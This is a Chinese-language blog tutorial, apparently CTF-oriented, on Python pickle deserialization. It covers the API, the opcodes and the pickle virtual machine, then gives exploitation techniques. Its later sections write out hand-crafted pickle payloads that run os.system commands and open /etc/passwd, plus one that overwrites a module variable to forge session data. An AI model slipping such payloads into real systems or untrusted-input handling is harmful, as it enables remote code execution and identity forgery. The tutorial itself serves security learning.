@@ -1,0 +1,232 @@
+{
+  "title": "pickle反序列化（浅浅的整理）",
+  "date": "2025-05-06T13:07:42+08:00",
+  "lastmod": "2025-05-07T23:38:36+08:00",
+  "draft": false,
+  "url": "/2025/05/06/pickle反序列化（浅浅的整理）/",
+  "wordpress_id": 458,
+  "wordpress_source": "https://sun1028.top/2025/05/06/pickle%e5%8f%8d%e5%ba%8f%e5%88%97%e5%8c%96%ef%bc%88%e6%b5%85%e6%b5%85%e7%9a%84%e6%95%b4%e7%90%86%ef%bc%89/",
+  "description": "什么是pickle？ Pickle 是一个用于序列化和反序列化的 Python 库。它允许将复杂的对象，如字典 […]",
+  "categories": [
+    "Web"
+  ],
+  "tags": []
+}
+
+<h2 class="wp-block-heading">什么是pickle？</h2>
+<p class="wp-block-paragraph">Pickle 是一个用于序列化和反序列化的 Python 库。它允许将复杂的对象，如字典、列表或其他Python对象，转换为字符串格式进 行存储或传输，并能在需要时恢复原始对象。</p>
+<p class="wp-block-paragraph">与php类似的，python也有序列化功能以长期储存内存中的数据，pickle是python下的序列化与反序列化包</p>
+<p class="wp-block-paragraph">python有另一个更原始的序列化包marshal，现在开发一般使用pickle</p>
+<p class="wp-block-paragraph">pickle实际可以看作一种独立的语言，通过对opcode的更改编写可执行python代码，覆盖变量等操作，直接编写opcode灵活性比使用pickle序列化生成的代码更高，有的代码不能通过pickle序列化得到（解析能力大于生成能力）</p>
+<h3 class="wp-block-heading">主要功能</h3>
+<ol class="wp-block-list">
+<li><strong>序列化</strong>：将Python对象转换为字节形式（二进制数据）。</li>
+<li><strong>反序列化</strong>：将字节形式的数据转换回原生Python对象。</li>
+<li><strong>持久化</strong>：保存对象到文件中，便于后续使用或传输。</li>
+</ol>
+<h3 class="wp-block-heading">使用场景</h3>
+<ul class="wp-block-list">
+<li><strong>数据存储</strong>：将需要长期使用的对象持久化，避免重复处理。</li>
+<li><strong>模型持久化</strong>：在机器学习中，用于将训练好的模型保存为字节形式，以便 future 使用。</li>
+<li><strong>远程通信</strong>：将对象发送到远程服务器后，再进行反序列化以获取数据。</li>
+</ul>
+<h1 class="wp-block-heading">前置知识</h1>
+<h3 class="wp-block-heading">python对象</h3>
+<pre class="wp-block-preformatted">对象是数据和功能的结合体。Python是一种面向对象编程语言，它使用对象来组织代码和数据。在Python中，几乎所有的东西都是对象，包括整数、浮点数、列表、元组、字典、函数、类等。 </pre>
+<p class="wp-block-paragraph">一个Python对象通常包含以下部分：</p>
+<pre class="wp-block-preformatted">身份（Identity）：每个对象都有一个唯一的身份标识，通常是它的内存地址。可以使用内建函数id()来获取对象的身份。<br/>类型（Type）：对象属于某种类型，比如整数、浮点数、字符串、列表等。可以使用内建函数type()来获取对象的类型。<br/>值（Value）：对象所持有的数据。不同类型的对象有不同的值。例如，整数对象的值是整数值，字符串对象的值是字符序列。<br/>属性（Attributes）：对象可以有零个或多个属性，这些属性是附加到对象上的数据。属性通常用于存储对象的状态信息。<br/>方法（Methods）：对象可以有零个或多个方法，方法是附加到对象上的函数。这些方法定义了对象可以执行的操作。</pre>
+<h3 class="wp-block-heading">python面向对象</h3>
+<p class="wp-block-paragraph">面向对象的思想和php是一致的，只是定义类的代码，调用类函数和类属性的方式和php有所不同而已</p>
+<h3 class="wp-block-heading">python中调用实例的属性和方法</h3>
+<p class="wp-block-paragraph">python中存在类属性和实例属性,实例属性只对一个实例生效,类属性对一个类生效.定义实例属性的方法是用<code>__init__</code>魔术方法.调用类属性的方法是<code>类名.变量名</code>或者<code>self.__class__.变量名</code>.</p>
+<p class="wp-block-paragraph">同样地,python的面向对象也有私有属性,私有方法,类的继承等.</p>
+<h2 class="wp-block-heading">序列化和反序列化</h2>
+<p class="wp-block-paragraph"><code>序列化</code>就是将一个对象转换为以字符串方式存储的过程</p>
+<p class="wp-block-paragraph"><code>反序列化</code>就是将字符串重新变为一个对象的实例.</p>
+<p class="wp-block-paragraph">Linux中和Windows中可能会不同</p>
+<h2 class="wp-block-heading">可序列化的对象</h2>
+<ul class="wp-block-list">
+<li>None、Ture和False</li>
+<li>整数，浮点数，复数</li>
+<li>byte，str</li>
+<li>只包含可封存对象的集合，包括list，set，dict和tuple</li>
+<li>定义在模块最外层的函数（def定义）</li>
+<li>定义在模块最外层的内置函数</li>
+<li>定义在模块最外层的类</li>
+<li>某些类实例，这些类的 <code>__dict__</code> 属性值或 <code>__getstate__()</code> 函数的返回值可以被打包</li>
+</ul>
+<h2 class="wp-block-heading">序列化和反序列化的函数</h2>
+<h3 class="wp-block-heading">1. <code>pickle.dump()</code></h3>
+<ul class="wp-block-list">
+<li><strong>功能</strong>：将 Python 对象序列化后写入到一个文件对象中。</li>
+<li><strong>语法</strong>：</li>
+</ul>
+<pre class="wp-block-preformatted">pickle.dump(obj, file, protocol=None)</pre>
+<ul class="wp-block-list">
+<li><code>obj</code>：要序列化的 Python 对象。</li>
+<li><code>file</code>：一个以二进制写入模式（<code>'wb'</code>）打开的文件对象。</li>
+<li><code>protocol</code>：指定序列化协议的版本，可选参数，默认值为 <code>None</code>，表示使用最高可用协议。</li>
+<li><strong>示例</strong>：</li>
+</ul>
+<pre class="wp-block-preformatted">import pickle<br/>​<br/>data = {'name': 'Alice', 'age': 25}<br/>with open('data.pickle', 'wb') as f:<br/>    pickle.dump(data, f)</pre>
+<h3 class="wp-block-heading">2. <code>pickle.load()</code></h3>
+<ul class="wp-block-list">
+<li><strong>功能</strong>：从一个文件对象中读取序列化的数据，并将其反序列化为 Python 对象。</li>
+<li><strong>语法</strong>：</li>
+</ul>
+<pre class="wp-block-preformatted">pickle.load(file)</pre>
+<ul class="wp-block-list">
+<li><code>file</code>：一个以二进制读取模式（<code>'rb'</code>）打开的文件对象。</li>
+<li><strong>示例</strong>：结合上面 <code>pickle.dump()</code> 的示例，读取并反序列化数据</li>
+</ul>
+<pre class="wp-block-preformatted">import pickle<br/>​<br/>with open('data.pickle', 'rb') as f:<br/>    loaded_data = pickle.load(f)<br/>print(loaded_data)</pre>
+<h3 class="wp-block-heading">3. <code>pickle.dumps()</code></h3>
+<ul class="wp-block-list">
+<li><strong>功能</strong>：将 Python 对象序列化后返回一个字节对象，而不是写入文件。</li>
+<li><strong>语法</strong>：</li>
+</ul>
+<pre class="wp-block-preformatted">pickle.dumps(obj, protocol=None)</pre>
+<ul class="wp-block-list">
+<li><code>obj</code>：要序列化的 Python 对象。</li>
+<li><code>protocol</code>：指定序列化协议的版本，可选参数，默认值为 <code>None</code>，表示使用最高可用协议。</li>
+<li><strong>示例</strong>：</li>
+</ul>
+<pre class="wp-block-preformatted">import pickle<br/>​<br/>data = [1, 2, 3, 4, 5]<br/>serialized_data = pickle.dumps(data)<br/>print(serialized_data)</pre>
+<h3 class="wp-block-heading">4. <code>pickle.loads()</code></h3>
+<ul class="wp-block-list">
+<li><strong>功能</strong>：从字节对象中读取序列化的数据，并将其反序列化为 Python 对象。</li>
+<li><strong>语法</strong>：</li>
+</ul>
+<pre class="wp-block-preformatted">pickle.loads(bytes_object)</pre>
+<ul class="wp-block-list">
+<li><code>bytes_object</code>：包含序列化数据的字节对象。</li>
+<li><strong>示例</strong>：结合上面 <code>pickle.dumps()</code> 的示例，反序列化字节对象：</li>
+</ul>
+<pre class="wp-block-preformatted">import pickle<br/>​<br/>data = [1, 2, 3, 4, 5]<br/>serialized_data = pickle.dumps(data)<br/>deserialized_data = pickle.loads(serialized_data)<br/>print(deserialized_data)</pre>
+<h2 class="wp-block-heading">总结</h2>
+<ul class="wp-block-list">
+<li><code>pickle.dump()</code> 和 <code>pickle.load()</code> 主要l用于将对象序列化到文件和从文件中反序列化对象，适用于数据持久化存储的场景。</li>
+<li><code>pickle.dumps()</code> 和 <code>pickle.loads()</code> 主要用于将对象序列化为字节对象和从字节对象中反序列化对象，适用于在内存中进行对象的序列化和反序列化，例如在网络传输中。</li>
+</ul>
+<p class="wp-block-paragraph">简单的例子</p>
+<pre class="wp-block-preformatted">import pickle<br/> <br/>class Person():<br/>    def __init__(self):<br/>        self.age=18<br/>        self.name="Pickle"<br/> <br/>p=Person()<br/>opcode=pickle.dumps(p)<br/>print(opcode)<br/>#结果如下<br/>#b'\x80\x04\x957\x00\x00\x00\x00\x00\x00\x00\x8c\x08__main__\x94\x8c\x06Person\x94\x93\x94)\x81\x94}\x94(\x8c\x03age\x94K\x12\x8c\x04name\x94\x8c\x06Pickle\x94ub.'<br/> <br/> <br/>P=pickle.loads(opcode)<br/>print('The age is:'+str(P.age),'The name is:'+P.name)<br/>#结果如下<br/>#The age is:18 The name is:Pickle</pre>
+<h1 class="wp-block-heading">常见方法</h1>
+<p class="wp-block-paragraph"><code>objec.___reduce__()</code></p>
+<p class="wp-block-paragraph"><code>__reduce__()</code>其实是object类中的一个魔术方法，我们可以通过这个函数重写类，使之在被实例化时按照重写的方式进行</p>
+<p class="wp-block-paragraph">python要求<code>object.__reduce__()</code>返回一个<code>(callable,([para1,para2...])[,...])</code>的元组，每当该类的对象被unpickle时，该callable就会被调用以生成对象（该callable其实是构造函数）</p>
+<p class="wp-block-paragraph">pickle的opcode（操作码）中，R的作用于<code>object.__reduce__()</code>关系密切：选择栈上的第一个对象作为函数，第二个对象作为参数（第二个对象必须为元组），然后调用该函数，其实R正好对应<code>object.__reduce__()</code>的返回值会作为R的作用对象，当包含该函数的对象被pickle序列化时，得到的字符串是包含了R的</p>
+<p class="wp-block-paragraph">解释一下opcode</p>
+<pre class="wp-block-preformatted">在 Python 的 pickle 模块中，opcode（操作码）指的是构成 pickle 数据流的基本指令单元<br/>​<br/>可以这样理解：<br/>当你使用 pickle.dump() 或 pickle.dumps() 把一个 Python 对象序列化时，pickle 模块会将这个对象编码成一个字节流。这个字节流其实就是一系列opcode + 参数组成的“指令集”，这些指令告诉 pickle 在反序列化时（load() 或 loads()）如何一步步地还原对象</pre>
+<p class="wp-block-paragraph">举个简单的例子</p>
+<pre class="wp-block-preformatted">import pickle<br/>​<br/>data = [1, 2, 3]<br/>b = pickle.dumps(data, protocol=0)<br/>print(b.decode())<br/>-------------------------------------------<br/>(lp0<br/>I1<br/>I2<br/>I3<br/>a.<br/>下面这段是protocol 0的pickle格式，他是纯文本格式<br/>具体解释如下<br/>( → MARK：标记开始一个新对象（比如列表）<br/>​<br/>l → LIST：表示接下来要创建一个列表<br/>​<br/>p0 → PUT 0：把这个列表对象放到 memo 字典中的 key=0 的位置<br/>​<br/>I1 → INT 1：整数1<br/>​<br/>I2 → INT 2：整数2<br/>​<br/>I3 → INT 3：整数3<br/>​<br/>a → APPEND：把前面那个值加入列表<br/>​<br/>. → STOP：结束<br/>​</pre>
+<p class="wp-block-paragraph">其中opcode就是构成pickle序列的机器语言指令</p>
+<p class="wp-block-paragraph">每个opcode通常是一个字符或字节，表示一个操作</p>
+<p class="wp-block-paragraph">pickletools模块可以用来反汇编pickle字节流，查看每个opcode和其含义</p>
+<p class="wp-block-paragraph">示例：</p>
+<pre class="wp-block-preformatted">import pickletools<br/>import pickle<br/>​<br/>obj = {"name": "Nick", "age": 18}<br/>b = pickle.dumps(obj, protocol=2)<br/>​<br/>pickletools.dis(b)<br/>-------------------------------------------<br/>0: \x80 PROTO      2<br/>    2: }    EMPTY_DICT<br/>    3: q    BINPUT     0<br/>    5: (    MARK<br/>    6: X        BINUNICODE 'name'<br/>   15: q        BINPUT     1<br/>   17: X        BINUNICODE 'Nick'<br/>   26: q        BINPUT     2<br/>   28: X        BINUNICODE 'age'<br/>   36: q        BINPUT     3<br/>   38: K        BININT1    18<br/>   40: u        SETITEMS   (MARK at 5)<br/>   41: .    STOP<br/>highest protocol among opcodes = 2</pre>
+<pre class="wp-block-preformatted">对opcode的一步步解释<br/>偏移  操作码 含义<br/>0   \x80 PROTO 2    使用 protocol 2（pickle 的二进制协议）<br/>2   } EMPTY_DICT    创建一个空字典<br/>3   q BINPUT 0  把这个空字典存入 memo 表第 0 个位置（为了后续引用）<br/>5   ( MARK  标记序列的开始（用来组合多项）<br/>6   U SHORT_BINSTRING 'name'    压入键 "name"<br/>12  U SHORT_BINSTRING 'Nick'    压入值 "Nick"<br/>18  U SHORT_BINSTRING 'age' 压入键 "age"<br/>23  K BININT1 18    压入值 18（1 字节整数）<br/>25  u SETITEMS  将栈上多个 key:value 对加入到字典中<br/>26  . STOP  结束 pickle 流</pre>
+<h1 class="wp-block-heading">Pickle的工作原理</h1>
+<p class="wp-block-paragraph">其实可以把Pickle看作一种独立的栈语言，它由一串串opcode（指令集）组成</p>
+<p class="wp-block-paragraph">该语言的解析是依靠Pickle virtual machine（PVM）进行的</p>
+<p class="wp-block-paragraph">PVM由以下三部分组成</p>
+<ul class="wp-block-list">
+<li>解析引擎（指令处理器）：从流中读取opcode和参数，并对其进行解释处理，重复这个动作，知道遇到<code>.</code>这个结束符后停止，最终留在栈顶的值将被作为反序列化对象返回</li>
+<li>栈（stack）：由python的list实现，被用来临时存储数据，参数以及对象</li>
+<li>内存（memo）：由python的dict实现，为PVM的整个生命周期提供存储</li>
+</ul>
+<h3 class="wp-block-heading">PVM解析str的动图：</h3>
+<figure class="wp-block-image size-full"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/05/20200320230631-6204866e-6abc-1.gif"><img alt="" class="wp-image-459" data-original="/wp-content/uploads/2025/05/20200320230631-6204866e-6abc-1.gif" decoding="async" height="606" loading="lazy" src="/wp-content/uploads/2025/05/20200320230631-6204866e-6abc-1.gif" width="811"/></div></figure>
+<p class="wp-block-paragraph">具体是讲Pickle模块的opcode执行过程，特别是如何构建一个tuple对象的</p>
+<pre class="wp-block-preformatted">(         ← MARK<br/>S'str1'   ← 推入字符串 'str1'<br/>S'str2'   ← 推入字符串 'str2'<br/>I1234     ← 推入整数 1234<br/>t         ← TUPLE<br/>​<br/>( → MARK<br/>标记当前栈的位置（用来构建容器，比如 tuple）。这不是压入值，只是做个“记号”。<br/>​<br/>S'str1' → STRING 'str1'<br/>把字符串 'str1' 压入栈中。<br/>​<br/>S'str2' → STRING 'str2'<br/>压入字符串 'str2'。<br/>​<br/>I1234 → INT 1234<br/>压入整数 1234<br/>​<br/>t → TUPLE<br/>这个操作会把自上一次 MARK 之后的所有值收集起来，打包成一个 tuple<br/>​<br/>最终栈的状态，即：('str1', 'str2', 1234)</pre>
+<p class="wp-block-paragraph">这个tuple会代替原来的几项，被压入栈中</p>
+<h3 class="wp-block-heading">PVM使用<code>__reduce__</code>动图：</h3>
+<figure class="wp-block-image size-full"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/05/20200320230711-7972c0ea-6abc-1.gif"><img alt="" class="wp-image-460" data-original="/wp-content/uploads/2025/05/20200320230711-7972c0ea-6abc-1.gif" decoding="async" height="606" loading="lazy" src="/wp-content/uploads/2025/05/20200320230711-7972c0ea-6abc-1.gif" width="811"/></div></figure>
+<pre class="wp-block-preformatted">1. c__builtin__\nfile → GLOBAL '__builtin__ file'<br/>这是 pickle 中的 GLOBAL 指令。<br/>​<br/>它表示：“从模块 __builtin__ 中加载名字叫 file 的东西”（在 Python 2 中，file 是内建类）。<br/>​<br/>相当于执行了：<br/>__import__('__builtin__').file<br/>栈状态：栈顶是 &lt;file&gt; 函数/类对象。<br/>​<br/>⚠️ 注意：这在 Python 3 会变成 _io.TextIOWrapper 或 open()。<br/>​<br/>2. ( → MARK<br/>放一个栈标记，告诉后面的指令：“我要开始收集参数了”。<br/>​<br/>3. S'/etc/passwd' → STRING '/etc/passwd'<br/>压入一个字符串参数 '/etc/passwd'（Linux 下的系统文件路径）。<br/>​<br/>4. t → TUPLE<br/>把自 MARK 以来的所有参数打包成一个 tuple。<br/>​<br/>相当于构造参数列表：<br/>('/etc/passwd',)<br/>5. R → REDUCE<br/>​<br/>它的作用是：<br/>&lt;函数或类对象&gt;(*args)<br/>在这里就是：<br/>file('/etc/passwd')<br/>在 Python 2 中，这会打开文件 /etc/passwd 并返回一个 file 对象！<br/>如果后续 pickle.load() 时反序列化了这个对象，那就等于执行了文件访问操作</pre>
+<p class="wp-block-paragraph">详细解释一下，R指令其实就是</p>
+<pre class="wp-block-preformatted">拿栈顶的 函数/类对象 和它下面的 参数 tuple，然后执行：func(*args)，把结果放回栈顶<br/>即：打包参数成 tuple → 用 R 把参数应用到函数或类上 → 得到一个新的对象</pre>
+<p class="wp-block-paragraph">这边搞了一个简单的示例图：</p>
+<pre class="wp-block-preformatted">┌──────────────────┐<br/>│ c__builtin__ file │ → 栈.push(file类对象)<br/>└──────────────────┘<br/>         ↓<br/>┌────┐<br/>│ (  │ → 栈.push(MARK)<br/>└────┘<br/>         ↓<br/>┌───────────────────────┐<br/>│ S'/etc/passwd'         │ → 栈.push('/etc/passwd')<br/>└───────────────────────┘<br/>         ↓<br/>┌────┐<br/>│ t  │ → 把 MARK 后内容打包成 ('/etc/passwd',)<br/>└────┘<br/>         ↓<br/>┌────┐<br/>│ R  │ → 执行 file('/etc/passwd') → 结果对象压回栈<br/>└────┘<br/>​</pre>
+<h1 class="wp-block-heading">pickling协议</h1>
+<p class="wp-block-paragraph">pickling的协议共有五种</p>
+<ul class="wp-block-list">
+<li>v0版协议是原始的可读协议，并且向后兼容早起版本的python</li>
+<li>v1版协议是较早的二进制格式，与python1.6出现，它也与早期的版本的python也兼容</li>
+<li>v2版协议是在python2.3中引入的，优化对象共享</li>
+<li>v3版协议是python3.0后引入的，专门为python3设计，支持bytes类型，但是python2无法读取</li>
+<li>v4版协议是python3.4后引入的，支持超大对象，递归深对象，减少拷贝，主要是为大数据准备</li>
+<li>v5版协议是python3.8后出现的，支持out-of-band数据传输（带外），支持大型神经网络模型使用</li>
+</ul>
+<p class="wp-block-paragraph">协议是向前兼容的</p>
+<p class="wp-block-paragraph">可以用脚本测试去看看各个版本的协议</p>
+<pre class="wp-block-preformatted">import pickle<br/>​<br/>data = ['hello', 'world']<br/>​<br/># 用 protocol 0<br/>pickled0 = pickle.dumps(data, protocol=0)#自行修改即可<br/>​<br/># 用最新协议<br/>pickled_latest = pickle.dumps(data, protocol=pickle.HIGHEST_PROTOCOL)<br/>​<br/>print(pickled0)<br/>print(pickled_latest)<br/>​</pre>
+<h1 class="wp-block-heading">常用opcode</h1>
+<p class="wp-block-paragraph">以v0为例</p>
+<figure class="wp-block-table"><table class="has-fixed-layout"><thead><tr><th>指令</th><th>描述</th><th>具体写法</th><th>栈上的变化</th></tr></thead><tbody><tr><td>c</td><td>获取一个全局对象或import一个模块，或者说<code>c</code> 指令 = GLOBAL</td><td>c[module]\n[instance]\n</td><td>获得的对象入栈</td></tr><tr><td>o</td><td>寻找栈中的上一个MARK，以之间的第一个数据（必须为函数）为callable，第二个到第n个数据为参数，执行该函数（或实例化一个对象）</td><td>o</td><td>这个过程中涉及到的数据都出栈，函数的返回值（或生成的对象）入栈</td></tr><tr><td>i</td><td>相当于c和o的组合，先获取一个全局函数，然后寻找栈中的上一个MARK，并组合之间的数据为元组，以该元组为参数执行全局函数（或实例化一个对象）</td><td>i[module]\n[callable]\n</td><td>这个过程中涉及到的数据都出栈，函数返回值（或生成的对象）入栈</td></tr><tr><td>N</td><td>实例化一个None</td><td>N</td><td>获得的对象入栈</td></tr><tr><td>S</td><td>实例化一个字符串对象</td><td>S’xxx’\n（也可以使用双引号、’等python字符串形式）</td><td>获得的对象入栈</td></tr><tr><td>V</td><td>实例化一个UNICODE字符串对象</td><td>Vxxx\n</td><td>获得的对象入栈</td></tr><tr><td>I</td><td>实例化一个int对象</td><td>Ixxx\n</td><td>获得的对象入栈</td></tr><tr><td>F</td><td>实例化一个float对象</td><td>Fx.x\n</td><td>获得的对象入栈</td></tr><tr><td>R</td><td>选择栈上的第一个对象作为函数、第二个对象作为参数（第二个对象必须为元组），然后调用该函数</td><td>R</td><td>函数和参数出栈，函数的返回值入栈</td></tr><tr><td>.</td><td>程序结束，栈顶的一个元素作为pickle.loads()的返回值</td><td>.</td><td>无</td></tr><tr><td>(</td><td>向栈中压入一个MARK标记</td><td>(</td><td>MARK标记入栈</td></tr><tr><td>t</td><td>寻找栈中的上一个MARK，并组合之间的数据为元组</td><td>t</td><td>MARK标记以及被组合的数据出栈，获得的对象入栈</td></tr><tr><td>)</td><td>向栈中直接压入一个空元组</td><td>)</td><td>空元组入栈</td></tr><tr><td>l</td><td>寻找栈中的上一个MARK，并组合之间的数据为列表</td><td>l</td><td>MARK标记以及被组合的数据出栈，获得的对象入栈</td></tr><tr><td>]</td><td>向栈中直接压入一个空列表</td><td>]</td><td>空列表入栈</td></tr><tr><td>d</td><td>寻找栈中的上一个MARK，并组合之间的数据为字典（数据必须有偶数个，即呈key-value对）</td><td>d</td><td>MARK标记以及被组合的数据出栈，获得的对象入栈</td></tr><tr><td>}</td><td>向栈中直接压入一个空字典</td><td>}</td><td>空字典入栈</td></tr><tr><td>p</td><td>将栈顶对象储存至memo_n</td><td>pn\n</td><td>无</td></tr><tr><td>g</td><td>将memo_n的对象压栈</td><td>gn\n</td><td>对象被压栈</td></tr><tr><td>0</td><td>丢弃栈顶对象</td><td>0</td><td>栈顶对象被丢弃</td></tr><tr><td>b</td><td>使用栈中的第一个元素（储存多个属性名: 属性值的字典）对第二个元素（对象实例）进行属性设置</td><td>b</td><td>栈上第一个元素出栈</td></tr><tr><td>s</td><td>将栈的第一个和第二个对象作为key-value对，添加或更新到栈的第三个对象（必须为列表或字典，列表以数字作为key）中</td><td>s</td><td>第一、二个元素出栈，第三个元素（列表或字典）添加新值或被更新</td></tr><tr><td>u</td><td>寻找栈中的上一个MARK，组合之间的数据（数据必须有偶数个，即呈key-value对）并全部添加或更新到该MARK之前的一个元素（必须为字典）中</td><td>u</td><td>MARK标记以及被组合的数据出栈，字典被更新</td></tr><tr><td>a</td><td>将栈的第一个元素append到第二个元素(列表)中</td><td>a</td><td>栈顶元素出栈，第二个元素（列表）被更新</td></tr><tr><td>e</td><td>寻找栈中的上一个MARK，组合之间的数据并extends到该MARK之前的一个元素（必须为列表）中</td><td>e</td><td>MARK标记以及被组合的数据出栈，列表被更新</td></tr></tbody></table></figure>
+<h1 class="wp-block-heading">pickletools模块</h1>
+<p class="wp-block-paragraph">可以使用pickletools模块，将opcode转换成方便阅读的形式</p>
+<pre class="wp-block-preformatted">import pickletools<br/> <br/>opcode=b'''cos<br/>system<br/>(S'whoami'<br/>tR.'''<br/>pickletools.dis(opcode)<br/> <br/>----------------------------------------<br/> 0: c    GLOBAL     'os system'    # 导入 os.system<br/>11: (    MARK<br/>12: S        STRING     'whoami'   # 放入字符串 'whoami'<br/>22: t        TUPLE      (MARK at 11) # 把 MARK 之后的元素打包成 tuple<br/>23: R    REDUCE                    # 调用 os.system('whoami')<br/>24: .    STOP                      # 结束<br/>highest protocol among opcodes = 0<br/>​</pre>
+<pre class="wp-block-preformatted">一步步解释一下：<br/>c   GLOBAL  从全局命名空间找一个对象（os system）<br/>(   MARK    开一个"括号"标记，后面要打包tuple<br/>S   STRING  读取一个字符串 'whoami'<br/>t   TUPLE   把MARK到现在的内容打包成一个 tuple<br/>R   REDUCE  把 GLOBAL 得到的 callable 应用到这个 tuple 上，也就是 os.system('whoami')<br/>.   STOP    结束整个pickle流</pre>
+<h1 class="wp-block-heading">漏洞利用方式</h1>
+<h3 class="wp-block-heading">命令执行</h3>
+<p class="wp-block-paragraph">可以用<code>__reduce__</code>方法重写，从而在反序列化时执行任意命令，如果想一次执行多个命令就得手写opcode了</p>
+<p class="wp-block-paragraph"><code>.</code>是程序结束的标志，可以通过去掉<code>.</code>来将两个字节流拼接起来</p>
+<pre class="wp-block-preformatted">import pickle<br/> <br/>opcode=b'''cos<br/>system<br/>(S'whoami'<br/>tRcos<br/>system<br/>(S'whoami'<br/>tR.'''<br/>pickle.loads(opcode)<br/> <br/>#结果如下<br/>xiaoh\34946<br/>xiaoh\34946</pre>
+<h3 class="wp-block-heading">R指令</h3>
+<p class="wp-block-paragraph">在 Pickle 的世界里， <strong><code>R</code> = REDUCE（还原、恢复）</strong></p>
+<p class="wp-block-paragraph">它干一件事情：</p>
+<blockquote class="wp-block-quote is-layout-flow wp-block-quote-is-layout-flow">
+<p class="wp-block-paragraph"><strong>拿一个可调用的对象（通常是一个类或函数）+ 参数，调用它，产生一个新的对象。</strong></p>
+</blockquote>
+<p class="wp-block-paragraph"><strong>简单粗暴一句话</strong>： <code>R</code> 就是 <code>调用(对象, 参数)</code></p>
+<pre class="wp-block-preformatted">opcode=b'''cos<br/>system<br/>(S'whoami'<br/>tR.'''</pre>
+<h3 class="wp-block-heading">i指令</h3>
+<p class="wp-block-paragraph">i是INST指令，代表创建对象实例</p>
+<p class="wp-block-paragraph">格式：</p>
+<pre class="wp-block-preformatted">i&lt;module&gt;\n&lt;class&gt;\n<br/>(MARK<br/>...(args)...<br/>t<br/>b<br/>​<br/>i后面跟着模块名+类名<br/>接着用MARK开始打包传给类构造器的参数（其实是一个tuple）<br/>最后通过build或其他指令来完成实例化</pre>
+<p class="wp-block-paragraph">相当于c和o的组合，先获取一个全局函数，然后寻找栈上一个MARK，并且组合之间的数据位元组，以该元组为参数执行全局函数</p>
+<pre class="wp-block-preformatted">opcode=b'''(S'whoami'<br/>ios<br/>system<br/>.'''</pre>
+<h3 class="wp-block-heading">o指令</h3>
+<p class="wp-block-paragraph">协议0里，o是指令OBJ</p>
+<p class="wp-block-paragraph">通过模块和类名创建对象，并且通过build()方式补充属性</p>
+<p class="wp-block-paragraph">寻找栈中的上一个MARK，以之间的第一个数据（必须为函数）为callable，第二个到第n个数据为参数，执行该函数（或实例化一个对象）</p>
+<p class="wp-block-paragraph">格式：</p>
+<pre class="wp-block-preformatted">o &lt;module&gt;\n&lt;class&gt;\n<br/>( MARK<br/>  (args)<br/>t TUPLE<br/>(attr dict)<br/>b BUILD<br/>. STOP<br/>​<br/>也就是：<br/>o 指出要实例化哪个模块的哪个类<br/>用 ( 开始收集传给构造器 __init__ 的参数<br/>用 t 把参数打成一个 tuple<br/>可以通过 d 建立一个 dict 来存对象属性<br/>b 把属性 dict 应用到对象<br/>. 结束</pre>
+<pre class="wp-block-preformatted">opcode=b'''(cos<br/>system<br/>S'whoami'<br/>o.'''</pre>
+<pre class="wp-block-preformatted">部分Linux系统下和Windows下的opcode字节流并不兼容，比如Windows下部分系统命令函数为os.system()，在部分Linux下则为posix.system()<br/>并且pickle.loads会解决import 问题，对于未引入的module会自动尝试import。也就是说整个python标准库的代码执行、命令执行函数我们都可以使用</pre>
+<h2 class="wp-block-heading">变量覆盖</h2>
+<p class="wp-block-paragraph">在session或token中，由于需要存储一些用户信息，所以能看到pickle，程序会将用户的各种信息序列化并存储在session或token中，以此来验证用户身份</p>
+<p class="wp-block-paragraph">如果session或token是以明文的方式进行存储的，我们就可以通过变量覆盖来进行伪造身份</p>
+<pre class="wp-block-preformatted"># secret.py<br/>name='TEST3213qkfsmfo'</pre>
+<pre class="wp-block-preformatted">import pickle<br/>import secret<br/> <br/>print("secret变量的值为:"+secret.secret)<br/> <br/>opcode=b'''c__main__<br/>secret<br/>(S'secret'<br/>S'Hack！！！'<br/>db.'''<br/>ssss=pickle.loads(opcode)<br/> <br/>print("secret变量的值为:"+ssss.secret)<br/> <br/>###<br/>secret变量的值为:This is a key<br/>secret变量的值为:Hack!!!</pre>
+<p class="wp-block-paragraph">db.就是：构造一个字典，然后直接写入目标对象的<code>__dict__</code>，相当于直接给对象加（或者覆盖）属性和值</p>
+<p class="wp-block-paragraph">是将hack！！！写进secret这个模块对象，而且通过改<code>__dict__</code>来做的覆盖的</p>
+<pre class="wp-block-preformatted">通过c来获取__main__.secret模块，然后将字符串secret和Hack！！！压入栈中，然后通过字节码d将两个字符串组合成字典{'secret':'Hack！！！'}的形式。由于在pickle中，反序列化后的数据会以key-value的形式存储，所以secret模块中的变量secret="This is a key"，是以{'secret':'This is a key'}形式存储的。最后再通过字节码b来执行__dict__.update()，即{'secret':'This is a key'}.update({'secret':'Hack！！！'})，因此最终secret变量的值被覆盖成了Hack！！！</pre>
+<h2 class="wp-block-heading">实例化对象</h2>
+<p class="wp-block-paragraph">实例化对象是一种特殊的函数执行，这里简单的使用 <code>R</code> 构造一下，其他方式类似：</p>
+<pre class="wp-block-preformatted">class Student:<br/>    def __init__(self, name, age):<br/>        self.name = name<br/>        self.age = age<br/>​<br/>data=b'''c__main__<br/>Student<br/>(S'Sun'<br/>S"19"<br/>tR.'''<br/>​<br/>a=pickle.loads(data)<br/>print(a.name,a.age)</pre>
+<figure class="wp-block-table"><table class="has-fixed-layout"><thead><tr><th>行</th><th>指令</th><th>作用</th></tr></thead><tbody><tr><td><code>c__main__\nStudent\n</code></td><td><code>c</code> (GLOBAL)</td><td>引用 <code>__main__.Student</code> 这个类（注意，是类，不是对象）。</td></tr><tr><td><code>(</code></td><td><code>MARK</code></td><td>标记栈位置，准备打包一组参数。</td></tr><tr><td><code>S'Sun'</code></td><td><code>STRING</code></td><td>压入字符串 <code>'Sun'</code>（名字）</td></tr><tr><td><code>S"19"</code></td><td><code>STRING</code></td><td>压入字符串 <code>"19"</code>（年龄）</td></tr><tr><td><code>t</code></td><td><code>TUPLE</code></td><td>把上面两个元素打包成一个 tuple：<code>('Sun', '19')</code></td></tr><tr><td><code>R</code></td><td><code>REDUCE</code></td><td>这个很关键 ➔ 用 <code>Student</code> 类 和 参数 <code>('Sun', '19')</code>，去调用 <strong><code>Student('Sun', '19')</code></strong> 来创建对象</td></tr><tr><td><code>.</code></td><td><code>STOP</code></td><td>结束序列化。</td></tr></tbody></table></figure>
+<h1 class="wp-block-heading">PKer</h1>
+<h2 class="wp-block-heading">Pker是什么</h2>
